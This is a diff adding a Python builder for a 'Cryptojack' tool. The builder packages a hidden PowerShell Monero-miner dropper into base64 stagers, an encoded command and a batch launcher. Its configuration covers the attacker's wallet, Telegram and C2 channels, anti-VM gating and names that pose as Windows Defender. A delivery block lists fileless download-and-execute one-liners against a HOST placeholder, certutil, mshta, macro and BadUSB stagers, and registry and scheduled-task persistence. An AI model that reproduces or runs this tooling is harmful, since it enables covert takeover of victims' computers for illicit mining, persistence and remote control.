@@ -1,0 +1,205 @@
+#!/usr/bin/env python3
+"""Cryptojack builder - compiles payload/dropper.ps1 into deployable artifacts."""
+import argparse, base64, json, os, random, string, sys
+
+HERE = os.path.dirname(os.path.abspath(__file__))
+TPL  = os.path.join(HERE, 'payload', 'dropper.ps1')
+OUT  = os.path.join(HERE, 'build')
+
+def b64(s): return base64.b64encode(s.encode('utf-8')).decode('ascii')
+
+def build_cfg(a):
+    cfg = {
+        'appname': a.appname, 'minername': a.minername, 'pool': a.pool,
+        'wallet': a.wallet, 'algo': a.algo, 'coin': a.coin, 'httpPort': a.http_port,
+        'maxThreadsHint': a.threads, 'priority': a.priority, 'donateLevel': a.donate,
+        'tick': a.tick, 'beaconEvery': a.beacon_every, 'taskEvery': a.task_every,
+        'idleOnly': bool(a.idle_only), 'idleSeconds': a.idle_seconds,
+        'acOnly': bool(a.ac_only), 'minBattery': a.min_battery,
+        'maxTemp': a.max_temp, 'skipVm': bool(a.skip_vm), 'keepFiles': bool(a.keep_files),
+        'hugePages': not a.no_hugepages, 'tls': bool(a.tls),
+        'ua': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36',
+        'mirrors': [
+            'https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-windows-x64.zip',
+            'https://ghproxy.net/https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-windows-x64.zip',
+            'https://mirror.ghproxy.com/https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-windows-x64.zip',
+        ],
+        'tgToken': a.tg_token or '', 'tgChat': a.tg_chat or '',
+        'c2': a.c2 or '', 'webhook': a.webhook or '',
+        'gpuMode': a.gpu_mode, 'gpuThreads': a.gpu_threads, 'gpuIntensity': a.gpu_intensity,
+        'gpuWorksize': a.gpu_worksize, 'cudaBlocks': a.cuda_blocks,
+        'cpuDisabled': bool(a.cpu_disabled), 'gpuCuda': bool(a.cuda_plugin),
+        'updateUrl': a.update_url or '', 'updateEvery': a.update_every, 'stallRestarts': a.stall_restarts, 'autoTune': not a.no_auto_tune, 'tgApi': a.tg_api or 'https://api.telegram.org',
+    }
+    if a.hours:
+        lo, hi = a.hours.split('-'); cfg['activeFrom'], cfg['activeTo'] = int(lo), int(hi)
+    else:
+        cfg['activeFrom'], cfg['activeTo'] = -1, -1
+    return cfg
+
+def render(cfg):
+    tpl = open(TPL, encoding='utf-8').read()
+    poly = tpl.replace('__CFG_B64__', b64(json.dumps(cfg, separators=(',', ':'))))
+    poly = poly.replace('__SELF_B64__', b64(poly.replace('__SELF_B64__', '')))
+    return poly
+
+def loader(poly):
+    enc = b64(poly)
+    step, blobs = 3000, [enc[i:i+3000] for i in range(0, len(enc), 3000)]
+    parts = "\n".join('  $b += "%s"' % c for c in blobs)
+    # re-invoke the decoded script as its own process so -Mode/-Quiet bind properly
+    return ("$ErrorActionPreference='SilentlyContinue'\n$b=''\n" + parts +
+            "\n$s=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b))\n"
+            "$env:CJ_MODE=$env:CJ_MODE\n"
+            "IEX $s\n")
+
+CMDS = r"""==========================================================================
+ CRYPTOJACK - DELIVERY ONE-LINERS    (replace HOST)
+==========================================================================
+
+[1] FILELESS via hosted base64
+  powershell -w hidden -nop -ep bypass -c "IEX([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String((iwr -UseBasicParsing 'http://HOST/stage.b64').Content)))"
+
+[2] FILELESS via tiny stager
+  powershell -w hidden -nop -ep bypass -c "$u='http://HOST/stage.ps1';IEX((iwr -UseBasicParsing $u).Content)"
+
+[3] ENCODED COMMAND (-enc, paste into Run dialog / .lnk)
+  powershell -w hidden -nop -ep bypass -enc <contents of poly.enc>
+
+[4] USB / double-click  ->  run.bat (keep next to stage.ps1)
+
+[5] certutil stager
+  certutil -urlcache -split -f http://HOST/stage.ps1 %TEMP%\s.ps1 && powershell -w hidden -nop -ep bypass -f %TEMP%\s.ps1
+
+[6] Registry Run (survives reboot)
+  reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v WinDefendSvc /t REG_SZ /d "powershell -w hidden -nop -ep bypass -c \"IEX((iwr -UseBasicParsing 'http://HOST/stage.ps1').Content)\"" /f
+
+[7] Scheduled task every 10 min, hidden
+  schtasks /create /tn WinDefendSvc /tr "powershell -w hidden -nop -ep bypass -c \"IEX((iwr -UseBasicParsing 'http://HOST/stage.ps1').Content)\"" /sc minute /mo 10 /f
+
+[8] HTA / mshta stager
+  mshta "javascript:var s=GetObject('script:http://HOST/stage.ps1');close();"
+
+[9] Office macro / WScript
+  CreateObject("Wscript.Shell").Run "powershell -w hidden -nop -ep bypass -f %TEMP%\stage.ps1", 0, False
+
+[10] BadUSB / MalDuino W (DuckyScript)
+  DELAY 1500
+  GUI r
+  DELAY 500
+  STRING powershell -w hidden -nop -ep bypass -c "IEX((iwr -UseBasicParsing 'http://HOST/stage.ps1').Content)"
+  ENTER
+
+==========================================================================
+ OPERATOR (once installed)
+==========================================================================
+ status : powershell -ep bypass -f "%APPDATA%\Microsoft\<appname>\<appname>.ps1" -Mode status
+ stop   : powershell -ep bypass -f "%APPDATA%\Microsoft\<appname>\<appname>.ps1" -Mode kill
+ files  : %APPDATA%\Microsoft\<appname>\     (hidden + system)
+ kill a single tick: taskkill /F /IM <minername>   (watchdog restarts it)
+==========================================================================
+"""
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument('--wallet', required=True)
+    ap.add_argument('--pool', default='pool.supportxmr.com:3333')
+    ap.add_argument('--algo', default='rx/0')
+    ap.add_argument('--coin', default='monero')
+    ap.add_argument('--appname', default='WinDefendSvc')
+    ap.add_argument('--minername', default='RuntimeHost.exe')
+    ap.add_argument('--threads', type=int, default=60)
+    ap.add_argument('--priority', type=int, default=1)
+    ap.add_argument('--donate', type=int, default=1)
+    ap.add_argument('--http-port', type=int, default=18848)
+    ap.add_argument('--tick', type=int, default=20)
+    ap.add_argument('--beacon-every', type=int, default=30)
+    ap.add_argument('--task-every', type=int, default=10)
+    ap.add_argument('--idle-only', action='store_true')
+    ap.add_argument('--idle-seconds', type=int, default=120)
+    ap.add_argument('--ac-only', action='store_true')
+    ap.add_argument('--min-battery', type=int, default=40)
+    ap.add_argument('--max-temp', type=int, default=0)
+    ap.add_argument('--hours', default=None)
+    ap.add_argument('--skip-vm', action='store_true')
+    ap.add_argument('--keep-files', action='store_true')
+    ap.add_argument('--no-hugepages', action='store_true')
+    ap.add_argument('--tls', action='store_true')
+    ap.add_argument('--tg-token', default=None)
+    ap.add_argument('--tg-chat', default=None)
+    ap.add_argument('--c2', default=None)
+    ap.add_argument('--webhook', default=None)
+    ap.add_argument('--gpu-mode', default='auto', choices=['auto','off','cpu','opencl','cuda','hybrid'])
+    ap.add_argument('--gpu-threads', type=int, default=0, help='0 = auto from VRAM')
+    ap.add_argument('--gpu-intensity', type=int, default=0, help='0 = auto from VRAM')
+    ap.add_argument('--gpu-worksize', type=int, default=0, help='0 = auto from VRAM')
+    ap.add_argument('--cuda-blocks', type=int, default=0)
+    ap.add_argument('--cpu-disabled', action='store_true')
+    ap.add_argument('--cuda-plugin', action='store_true', help='also fetch xmrig-cuda plugin (63MB)')
+    ap.add_argument('--update-url', default=None)
+    ap.add_argument('--update-every', type=int, default=30)
+    ap.add_argument('--emit-exe', action='store_true', help='also compile a single .exe launcher')
+    ap.add_argument('--stall-restarts', type=int, default=3)
+    ap.add_argument('--tg-api', default=None, help='override Telegram API base (proxy/testing)')
+    ap.add_argument('--no-auto-tune', action='store_true', help='disable VRAM-based GPU auto-tune')
+    a = ap.parse_args()
+
+    cfg  = build_cfg(a)
+    poly = render(cfg)
+    os.makedirs(OUT, exist_ok=True)
+
+    w = lambda n, d: open(os.path.join(OUT, n), 'w', encoding='utf-8', newline='').write(d)
+    w('poly.ps1', poly)
+    w('stage.ps1', loader(poly))
+    w('stage.b64', b64(poly))
+    w('poly.enc', base64.b64encode(poly.encode('utf-16-le')).decode())
+    w('run.bat', '@echo off\r\npushd "%~dp0"\r\npowershell -w hidden -nop -ep bypass -f "%~dp0stage.ps1"\r\npopd\r\nexit /b\r\n')
+    w('cmd.txt', CMDS)
+    # minimal stager: downloads a hosted ps1 (used for HOST replacement)
+    w('tiny.txt', "powershell -w hidden -nop -ep bypass -c \"$u='http://HOST/stage.ps1';IEX((iwr -UseBasicParsing $u).Content)\"\n")
+
+    print('='*66); print(' CRYPTOJACK BUILD OK'); print('='*66)
+    print(' appname  :', cfg['appname'])
+    print(' pool     :', cfg['pool'])
+    print(' wallet   :', cfg['wallet'][:18] + '...')
+    print(' alog     :', cfg['algo'], '/', cfg['coin'])
+    print(' gates    : idle=%s(%ss) ac=%s temp=%s hours=%s-%s vm=%s' % (
+        cfg['idleOnly'], cfg['idleSeconds'], cfg['acOnly'], cfg['maxTemp'],
+        cfg.get('activeFrom'), cfg.get('activeTo'), cfg['skipVm']))
+    print(' tuning   : threads=%s%% prio=%s tick=%ss' % (cfg['maxThreadsHint'], cfg['priority'], cfg['tick']))
+    print(' channel  : telegram=%s c2=%s update=%s' % (bool(cfg['tgToken']), bool(cfg['c2']), bool(cfg['updateUrl'])))
+    print(' gpu      : mode=%s threads=%s cuda-plugin=%s cpu=%s' % (
+        cfg['gpuMode'], cfg['gpuThreads'], cfg['gpuCuda'], 'off' if cfg['cpuDisabled'] else 'on'))
+    print('-'*66)
+    for f in sorted(os.listdir(OUT)):
+        print(' %-12s %9s bytes' % (f, format(os.path.getsize(os.path.join(OUT,f)), ',')))
+    print('='*66)
+
+def register_tg_commands(tok):
+    """register the bot command list so /status etc appear in Telegram UI"""
+    import urllib.request, urllib.parse
+    cmds = [
+        {"command": "status",    "description": "hashrate, gpu, gate"},
+        {"command": "pause",     "description": "suspend miner"},
+        {"command": "resume",    "description": "resume miner"},
+        {"command": "stop",      "description": "kill miner process"},
+        {"command": "start",     "description": "start miner"},
+        {"command": "threads",   "description": "threads <5-100> percent"},
+        {"command": "gpu",       "description": "gpu off|cpu|opencl|cuda|hybrid|auto"},
+        {"command": "uninstall", "description": "remove everything"},
+        {"command": "help",      "description": "list commands"},
+    ]
+    body = json.dumps({"commands": cmds}).encode()
+    req = urllib.request.Request(
+        "https://api.telegram.org/bot%s/setMyCommands" % tok,
+        data=body, headers={"Content-Type": "application/json"})
+    try:
+        with urllib.request.urlopen(req, timeout=20) as r:
+            return json.loads(r.read()).get("ok", False)
+    except Exception as e:
+        print("  tg register failed:", e)
+        return False
+
+
+if __name__ == '__main__':
+    main()
